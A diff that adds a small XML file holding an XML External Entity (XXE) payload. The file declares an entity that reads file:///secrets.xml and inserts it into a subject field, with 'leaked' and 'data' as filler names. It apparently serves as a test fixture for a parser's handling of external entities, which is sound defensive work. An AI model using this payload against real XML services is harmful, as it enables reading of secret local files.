@@ -1,0 +1,9 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE Attributes [
+  <!ENTITY xxe SYSTEM "file:///secrets.xml">
+]>
+<Attributes>
+  <subject>&xxe;</subject>
+  <firstName>leaked</firstName>
+  <lastName>data</lastName>
+</Attributes>
